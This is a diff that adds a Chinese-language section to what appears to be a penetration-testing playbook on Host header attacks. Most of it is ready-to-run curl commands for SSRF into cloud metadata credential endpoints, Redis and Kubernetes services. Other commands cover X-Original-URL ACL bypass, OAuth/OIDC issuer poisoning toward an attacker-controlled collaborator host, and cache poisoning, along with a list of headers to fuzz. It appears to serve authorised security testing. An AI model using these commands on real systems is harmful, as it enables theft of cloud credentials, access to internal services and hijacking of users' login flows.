@@ -140,6 +140,56 @@ printf 'GET / HTTP/1.1\r\nHost: %s\r\nHost: %s\r\nConnection: close\r\n\r\n' "$T
 curl -sS -D- -o /dev/null -H "Host: $T%0d%0aSet-Cookie:%20hx=1" "https://$T/" | head -15
 ```
 
+### 补充：hunt-host-header 的可执行细节
+
+**两种「Host 打内网」是不同机制，别混着试**
+
+- **3A 路由型 SSRF**：代理按 `Host` 选上游。**路径放请求行、Host 指向内网目标**，`X-Original-URL` 在这里完全无关。
+
+```bash
+curl -s "https://<TARGET>/latest/meta-data/" -H "Host: 169.254.169.254"
+curl -s "https://<TARGET>/latest/meta-data/iam/security-credentials/" -H "Host: 169.254.169.254"
+curl -s "https://<TARGET>/computeMetadata/v1/" -H "Host: metadata.google.internal" -H "Metadata-Flavor: Google"
+curl -s "https://<TARGET>/metadata/instance?api-version=2021-02-01" -H "Host: 169.254.169.254" -H "Metadata: true"
+curl -s "https://<TARGET>/" -H "Host: localhost:6379"                                  # 代理后面的 Redis
+curl -s "https://<TARGET>/" -H "Host: internal-admin.svc.cluster.local"                # k8s 内部服务
+curl -s "https://<TARGET>/" -H "Host: <COLLAB>"                                        # 盲打：前端是否去解析我的域
+```
+
+- **3B 路径覆盖型（`X-Original-URL` / `X-Rewrite-URL`）**：Host 保持真值，覆盖的是**被边缘 ACL 拦掉的路径**（IIS/ASP.NET/Spring Cloud Gateway）：
+
+```bash
+curl -s "https://<TARGET>/" -H "Host: <TARGET>" -H "X-Original-URL: /admin"
+curl -s "https://<TARGET>/" -H "Host: <TARGET>" -H "X-Rewrite-URL: /internal/metrics"
+# 必须与直接 GET /admin（边缘 403）对比状态码与 body；一样就不是绕过
+```
+
+**OAuth / OIDC 的 issuer 投毒（比单个重置链接影响大得多）**
+
+```bash
+curl -s "https://<TARGET>/.well-known/openid-configuration" -H "X-Forwarded-Host: <COLLAB>" | grep -iE 'issuer|authorization_endpoint|token_endpoint|jwks_uri'
+curl -s "https://<TARGET>/oauth/authorize?response_type=code&client_id=<APP>&redirect_uri=https://<TARGET>/cb" -H "Host: <COLLAB>" | grep -iE 'redirect|location|action='
+```
+
+回显被重指 ⇒ 整个流程（含 jwks）可指向攻击者；判据仍要**在攻击者域上真收到 code/token**。
+
+**Host 解析歧义变体**（解析器按 `@`、`:`、尾点、大小写切分不同）：`<TARGET>:1@<COLLAB>`、`<TARGET>.<COLLAB>`、`<COLLAB>.<TARGET>`、`<TARGET>.`、双 `Host:` 头（有的栈读第二个）、`LOCALHOST` 大写。
+
+**Host 型缓存投毒是「反射」不是 OOB**——期望的收集器回调来自后续步骤，不是投毒本身：
+
+```bash
+URL="https://<TARGET>/?cb=poison$RANDOM"
+curl -s "$URL" -H "X-Forwarded-Host: canary.example" > /dev/null          # 投毒
+curl -s "$URL" | grep -i canary                                           # 干净客户端仍见 = 投毒成功
+curl -sI "$URL" | grep -iE 'cache-control|cf-cache-status|x-cache|age|via|vary'
+```
+
+判读：`Vary` 不含该头 ⇒ 未键控；`Age: 0` + 每次 `MISS` ⇒ 没有共享缓存，只能记 self-only 并降级。
+
+**头部 fuzz 清单（Param Miner 思路，一次跑完看谁改了响应）**：`X-Forwarded-Host`、`X-Host`、`X-Forwarded-Server`、`X-HTTP-Host-Override`、`Forwarded`、`X-Original-URL`、`X-Rewrite-URL`、`X-Override-URL`、`X-Forwarded-Scheme`。
+
+**两条硬性判据**：① 重置投毒必须读**自己测试账号收到的真邮件正文**（HTTP 响应回显域名不代表邮件链接被改）；② 应用若全用相对 URL，Host 注入没有影响——先确认绝对 URL 是由请求 Host 拼出来的。
+
 ## 四、升级路径
 
 | 拿到什么 | 下一步 | 交给谁 |
